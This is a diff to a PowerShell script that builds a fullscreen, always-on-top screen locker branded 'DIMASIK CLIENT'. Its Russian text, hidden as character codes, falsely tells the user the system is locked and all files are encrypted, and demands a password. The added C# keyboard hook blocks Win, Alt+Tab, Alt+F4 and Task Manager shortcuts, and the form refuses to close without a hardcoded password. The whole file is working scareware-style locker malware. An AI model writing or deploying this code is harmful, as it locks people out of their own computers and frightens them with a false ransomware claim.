@@ -1,29 +1,192 @@
 Add-Type -AssemblyName System.Windows.Forms,System.Drawing
-$f=New-Object Windows.Forms.Form;$f.WindowState='Maximized';$f.FormBorderStyle='None';$f.TopMost=$true;$f.BackColor=[Drawing.Color]::FromArgb(18,18,18);$f.KeyPreview=$true
-$l1=New-Object Windows.Forms.Label;$l1.Text=-join([char[]](1050,1056,1048,1058,1048,1063,1045,1057,1050,1040,1071,32,1054,1064,1048,1041,1050,1040));$l1.ForeColor=[Drawing.Color]::FromArgb(255,70,70);$l1.Font=New-Object Drawing.Font("Segoe UI",36,'Bold');$l1.AutoSize=$true;$f.Controls.Add($l1)
-$l2=New-Object Windows.Forms.Label;$l2.Text=-join([char[]](1042,1072,1096,1072,32,1089,1080,1089,1090,1077,1084,1072,32,1079,1072,1073,1083,1086,1082,1080,1088,1086,1074,1072,1085,1072,46,10,1042,1089,1077,32,1092,1072,1081,1083,1099,32,1079,1072,1096,1080,1092,1088,1086,1074,1072,1085,1099,46,10,1042,1074,1077,1076,1080,1090,1077,32,1087,1072,1088,1086,1083,1100,58));$l2.ForeColor=[Drawing.Color]::LightGray;$l2.Font=New-Object Drawing.Font("Segoe UI",18);$l2.AutoSize=$true;$f.Controls.Add($l2)
-$t=New-Object Windows.Forms.TextBox;$t.Font=New-Object Drawing.Font("Segoe UI",20);$t.BackColor=[Drawing.Color]::FromArgb(30,30,30);$t.ForeColor=[Drawing.Color]::Red;$t.TextAlign='Center';$t.PasswordChar='*';$t.Width=400;$f.Controls.Add($t)
-$b=New-Object Windows.Forms.Button;$b.Text=-join([char[]](1056,1072,1079,1073,1083,1086,1082,1080,1088,1086,1074,1072,1090,1100));$b.Font=New-Object Drawing.Font("Segoe UI",16,'Bold');$b.BackColor=[Drawing.Color]::DarkRed;$b.ForeColor='White';$b.Width=400;$b.Height=50;$b.FlatStyle='Flat';$b.FlatAppearance.BorderSize=0;$f.Controls.Add($b)
-$script:canClose=$false
+[System.Windows.Forms.Application]::EnableVisualStyles()
 
-$f.Add_Shown({$cx=$f.ClientSize.Width/2;$cy=$f.ClientSize.Height/2;$l1.Left=$cx-($l1.Width/2);$l1.Top=$cy-220;$l2.Left=$cx-($l2.Width/2);$l2.Top=$cy-100;$t.Left=$cx-200;$t.Top=$cy+30;$b.Left=$cx-200;$b.Top=$cy+100;$f.Activate();$t.Focus()})
+# --- Улучшенный хук с использованием KBDLLHOOKSTRUCT (защита от залипания Alt) ---
+$hookCode = @"
+using System;
+using System.Diagnostics;
+using System.Runtime.InteropServices;
+
+public class KeyboardHook
+{
+    private const int WH_KEYBOARD_LL = 13;
+    private const int WM_KEYDOWN = 0x0100;
+    private const int WM_SYSKEYDOWN = 0x0104;
+    private static LowLevelKeyboardProc _proc = HookCallback;
+    private static IntPtr _hookID = IntPtr.Zero;
+    public static Action<string> OnBlockedKey;
+
+    public static void Hook() { _hookID = SetHook(_proc); }
+    public static void Unhook() { if (_hookID != IntPtr.Zero) { UnhookWindowsHookEx(_hookID); _hookID = IntPtr.Zero; } }
+
+    private static IntPtr SetHook(LowLevelKeyboardProc proc)
+    {
+        using (Process curProcess = Process.GetCurrentProcess())
+        using (ProcessModule curModule = curProcess.MainModule)
+        { return SetWindowsHookEx(WH_KEYBOARD_LL, proc, GetModuleHandle(curModule.ModuleName), 0); }
+    }
+
+    private delegate IntPtr LowLevelKeyboardProc(int nCode, IntPtr wParam, IntPtr lParam);
+
+    [StructLayout(LayoutKind.Sequential)]
+    public struct KBDLLHOOKSTRUCT
+    {
+        public uint vkCode;
+        public uint scanCode;
+        public uint flags;
+        public uint time;
+        public IntPtr dwExtraInfo;
+    }
+
+    private static IntPtr HookCallback(int nCode, IntPtr wParam, IntPtr lParam)
+    {
+        if (nCode >= 0 && (wParam == (IntPtr)WM_KEYDOWN || wParam == (IntPtr)WM_SYSKEYDOWN))
+        {
+            KBDLLHOOKSTRUCT kb = (KBDLLHOOKSTRUCT)Marshal.PtrToStructure(lParam, typeof(KBDLLHOOKSTRUCT));
+            int vkCode = (int)kb.vkCode;
+            bool isAlt = (kb.flags & 0x20) != 0; // LLKHF_ALTDOWN
+
+            // Win
+            if (vkCode == 0x5B || vkCode == 0x5C) {
+                if (OnBlockedKey != null) OnBlockedKey("Win");
+                return (IntPtr)1;
+            }
+            // Alt + Tab
+            if (vkCode == 0x09 && isAlt) {
+                if (OnBlockedKey != null) OnBlockedKey("Alt+Tab");
+                return (IntPtr)1;
+            }
+            // Alt + F4
+            if (vkCode == 0x73 && isAlt) {
+                if (OnBlockedKey != null) OnBlockedKey("Alt+F4");
+                return (IntPtr)1;
+            }
+            // Ctrl + Shift + Esc
+            if (vkCode == 0x1B && (GetAsyncKeyState(0x11) & 0x8000) != 0 && (GetAsyncKeyState(0x10) & 0x8000) != 0) {
+                if (OnBlockedKey != null) OnBlockedKey("TaskMgr");
+                return (IntPtr)1;
+            }
+        }
+        return CallNextHookEx(_hookID, nCode, wParam, lParam);
+    }
+
+    [DllImport("user32.dll")]
+    private static extern short GetAsyncKeyState(int vKey);
+    [DllImport("user32.dll", CharSet = CharSet.Auto, SetLastError = true)]
+    private static extern IntPtr SetWindowsHookEx(int idHook, LowLevelKeyboardProc lpfn, IntPtr hMod, uint dwThreadId);
+    [DllImport("user32.dll", CharSet = CharSet.Auto, SetLastError = true)]
+    [return: MarshalAs(UnmanagedType.Bool)]
+    private static extern bool UnhookWindowsHookEx(IntPtr hhk);
+    [DllImport("user32.dll", CharSet = CharSet.Auto, SetLastError = true)]
+    private static extern IntPtr CallNextHookEx(IntPtr hhk, int nCode, IntPtr wParam, IntPtr lParam);
+    [DllImport("kernel32.dll", CharSet = CharSet.Auto, SetLastError = true)]
+    private static extern IntPtr GetModuleHandle(string lpModuleName);
+}
+"@
+Add-Type -TypeDefinition $hookCode
+
+# --- Настройка окна ---
+$f = New-Object Windows.Forms.Form
+$f.WindowState = 'Maximized'; $f.FormBorderStyle = 'None'; $f.TopMost = $true
+$f.BackColor = [Drawing.Color]::Black; $f.KeyPreview = $true
+$prop = [System.Windows.Forms.Form].GetProperty("DoubleBuffered", [System.Reflection.BindingFlags]::Instance -bor [System.Reflection.BindingFlags]::NonPublic)
+$prop.SetValue($f, $true, $null)
+
+$script:canClose = $false
+$script:lastKeyPress = $null
+$global:keyboardHook = [KeyboardHook]
+
+# --- Обработчик хука ---
+[KeyboardHook]::OnBlockedKey = [Action[string]]{
+    param($key)
+    try {
+        $f.BeginInvoke([Action]{
+            if ($f.IsDisposed) { return }
+            $now = Get-Date
+            if (-not $script:lastKeyPress -or ($now - $script:lastKeyPress).TotalSeconds -gt 1.5) {
+                $script:lastKeyPress = $now
+                if ($key -eq "Win") { $msg = -join([char[]](1050,1083,1086,1087,1082,1072,32,87,105,110,32,1079,1072,1073,1083,1086,1082,1080,1088,1086,1074,1072,1085,1072,33)) }
+                elseif ($key -eq "Alt+Tab") { $msg = -join([char[]](1055,1077,1088,1077,1082,1083,1102,1095,1077,1085,1080,1077,32,1086,1082,1086,1085,32,1079,1072,1073,1083,1086,1082,1080,1088,1086,1074,1072,1085,1086,33)) }
+                elseif ($key -eq "Alt+F4") { $msg = -join([char[]](1047,1072,1082,1088,1099,1090,1080,1077,32,1086,1082,1086,1085,32,1079,1072,1073,1083,1086,1082,1080,1088,1086,1074,1072,1085,1086,33)) }
+                else { $msg = -join([char[]](1044,1080,1089,1087,1077,1090,1095,1077,1088,32,1079,1072,1073,1083,1086,1082,1080,1088,1086,1074,1072,1085,33)) }
+                [Windows.Forms.MessageBox]::Show($msg, "Security", "OK", "Error")
+                $t.Focus()
+            }
+        })
+    } catch {}
+}
+
+# --- Элементы ---
+$lBrand=New-Object Windows.Forms.Label;$lBrand.Text="[ DIMASIK CLIENT ]";$lBrand.ForeColor=[Drawing.Color]::FromArgb(0,255,0);$lBrand.BackColor=[Drawing.Color]::Transparent;$lBrand.Font=New-Object System.Drawing.Font("Consolas",28,[System.Drawing.FontStyle]::Bold);$lBrand.AutoSize=$true;$f.Controls.Add($lBrand)
+$l1=New-Object Windows.Forms.Label;$l1.Text=-join([char[]](1050,1056,1048,1058,1048,1063,1045,1057,1050,1040,1071,32,1054,1064,1048,1041,1050,1040));$l1.ForeColor=[Drawing.Color]::FromArgb(0,255,0);$l1.BackColor=[Drawing.Color]::Transparent;$l1.Font=New-Object System.Drawing.Font("Segoe UI",36,[System.Drawing.FontStyle]::Bold);$l1.AutoSize=$true;$f.Controls.Add($l1)
+$l2=New-Object Windows.Forms.Label;$l2.Text=-join([char[]](1042,1072,1096,1072,32,1089,1080,1089,1090,1077,1084,1072,32,1079,1072,1073,1083,1086,1082,1080,1088,1086,1074,1072,1085,1072,46,10,1042,1089,1077,32,1092,1072,1081,1083,1099,32,1079,1072,1096,1080,1092,1088,1086,1074,1072,1085,1099,46,10,1042,1074,1077,1076,1080,1090,1077,32,1087,1072,1088,1086,1083,1100,58));$l2.ForeColor=[Drawing.Color]::FromArgb(150,255,150);$l2.BackColor=[Drawing.Color]::Transparent;$l2.Font=New-Object System.Drawing.Font("Segoe UI",18);$l2.AutoSize=$true;$f.Controls.Add($l2)
+$t=New-Object Windows.Forms.TextBox;$t.Font=New-Object System.Drawing.Font("Segoe UI",20);$t.BackColor=[Drawing.Color]::FromArgb(0,20,0);$t.ForeColor=[Drawing.Color]::FromArgb(0,255,0);$t.BorderStyle='FixedSingle';$t.TextAlign='Center';$t.PasswordChar='*';$t.Width=400;$f.Controls.Add($t)
+$b=New-Object Windows.Forms.Button;$b.Text=-join([char[]](1056,1072,1079,1073,1083,1086,1082,1080,1088,1086,1074,1072,1090,1100));$b.Font=New-Object System.Drawing.Font("Segoe UI",16,[System.Drawing.FontStyle]::Bold);$b.BackColor=[Drawing.Color]::FromArgb(0,50,0);$b.ForeColor=[Drawing.Color]::FromArgb(0,255,0);$b.FlatStyle='Flat';$b.FlatAppearance.BorderSize=1;$b.FlatAppearance.BorderColor=[Drawing.Color]::FromArgb(0,255,0);$b.Width=400;$b.Height=50;$f.Controls.Add($b)
+
+# --- Снежинки ---
+$particles = New-Object System.Collections.ArrayList
+$rnd = New-Object System.Random
+for ($i=0; $i -lt 100; $i++) { [void]$particles.Add(@{ x = $rnd.Next(0, 1920); y = $rnd.Next(0, 1080); speed = $rnd.Next(2, 7); char = if ($rnd.Next(0,2) -eq 0) { "❄" } else { "*" } }) }
+$snowFont = New-Object System.Drawing.Font("Segoe UI", 16, [System.Drawing.FontStyle]::Bold)
+$snowBrush = New-Object System.Drawing.SolidBrush([System.Drawing.Color]::FromArgb(0, 200, 0))
+
+$f.Add_Paint({ param($s, $e) if ($f.IsDisposed) { return }; foreach ($p in $particles) { $e.Graphics.DrawString($p.char, $snowFont, $snowBrush, $p.x, $p.y) } })
+
+# --- Таймер ---
+$timer = New-Object System.Windows.Forms.Timer
+$timer.Interval = 40
+$timer.Add_Tick({
+    if ($f.IsDisposed) { $timer.Stop(); return }
+    foreach ($p in $particles) { $p.y += $p.speed; if ($p.y -gt $f.Height) { $p.y = -20; $p.x = $rnd.Next(0, $f.Width) } }
+    $f.Invalidate()
+})
+$timer.Start()
+
+# --- Запуск ---
+$f.Add_Shown({
+    try { [KeyboardHook]::Hook() } catch {}
+    $cx=$f.ClientSize.Width/2; $cy=$f.ClientSize.Height/2
+    $lBrand.Left=$cx-($lBrand.Width/2);$lBrand.Top=$cy-280
+    $l1.Left=$cx-($l1.Width/2);$l1.Top=$cy-180
+    $l2.Left=$cx-($l2.Width/2);$l2.Top=$cy-70
+    $t.Left=$cx-200;$t.Top=$cy+30
+    $b.Left=$cx-200;$b.Top=$cy+100
+    $f.Activate();$t.Focus()
+})
+
+# --- Клики по всему экрану возвращают фокус ---
 $f.Add_MouseDown({$t.Focus()})
+$lBrand.Add_MouseDown({$t.Focus()})
+$l1.Add_MouseDown({$t.Focus()})
+$l2.Add_MouseDown({$t.Focus()})
 
+# --- Проверка пароля ---
 $b.Add_Click({
+    if ($f.IsDisposed) { return }
     $h=0;foreach($c in $t.Text.ToCharArray()){$h = (($h -shl 5) - $h + [int]$c)}
-    if($h -eq 1511523){$script:canClose=$true;$f.Close()}
-    else{[Windows.Forms.MessageBox]::Show((-join([char[]](1053,1077,1074,1077,1088,1085,1099,1081,32,1087,1072,1088,1086,1083,1100,33))));$t.Clear();$t.Focus()}
+    if($h -eq 1511523){
+        $script:canClose=$true
+        try { [KeyboardHook]::Unhook() } catch {}
+        $timer.Stop()
+        $f.Close()
+    } else {
+        [Windows.Forms.MessageBox]::Show((-join([char[]](1053,1077,1074,1077,1088,1085,1099,1081,32,1087,1072,1088,1086,1083,1100,33))));$t.Clear();$t.Focus()
+    }
 })
 
 $t.Add_KeyDown({param($s,$e)if($e.KeyCode -eq 'Enter'){$b.PerformClick()}})
 
+# --- Страховка на уровне окна ---
 $f.Add_KeyDown({
     param($s,$e)
-    if($e.KeyCode -eq 'F11'){$e.SuppressKeyPress=$true;[Windows.Forms.MessageBox]::Show((-join([char[]](70,49,49,32,1079,1072,1073,1083,1086,1082,1080,1088,1086,1074,1072,1085,1086,33))))}
-    if($e.Control -and $e.Shift -and $e.KeyCode -eq 'Escape'){$e.SuppressKeyPress=$true;[Windows.Forms.MessageBox]::Show((-join([char[]](1044,1080,1089,1087,1077,1090,1095,1077,1088,32,1079,1072,1076,1072,1095,32,1079,1072,1073,1083,1086,1082,1080,1088,1086,1074,1072,1085,33))))}
-    if($e.KeyCode -eq 'Escape' -or ($e.Alt -and $e.KeyCode -eq 'F4')){$e.SuppressKeyPress=$true;[Windows.Forms.MessageBox]::Show((-join([char[]](1047,1072,1082,1088,1099,1090,1080,1077,32,1079,1072,1073,1083,1086,1082,1080,1088,1086,1074,1072,1085,1086,33))))}
+    if($e.KeyCode -eq 'F11'){ $e.SuppressKeyPress=$true; [Windows.Forms.MessageBox]::Show((-join([char[]](70,49,49,32,1079,1072,1073,1083,1086,1082,1080,1088,1086,1074,1072,1085,1086,33)))); $t.Focus(); return }
+    if($e.KeyCode -eq 'Escape' -or ($e.Alt -and $e.KeyCode -eq 'F4')){ $e.SuppressKeyPress=$true; [Windows.Forms.MessageBox]::Show((-join([char[]](1047,1072,1082,1088,1099,1090,1080,1077,32,1086,1082,1086,1085,32,1079,1072,1073,1083,1086,1082,1080,1088,1086,1074,1072,1085,1086,33)))); $t.Focus(); return }
 })
 
-$f.Add_FormClosing({param($s,$e)if(-not $script:canClose){$e.Cancel=$true}})
+$f.Add_FormClosing({
+    param($s,$e)
+    if(-not $script:canClose){ $e.Cancel=$true }
+    else { try { [KeyboardHook]::Unhook() } catch {}; $timer.Stop() }
+})
 
 [Windows.Forms.Application]::Run($f)
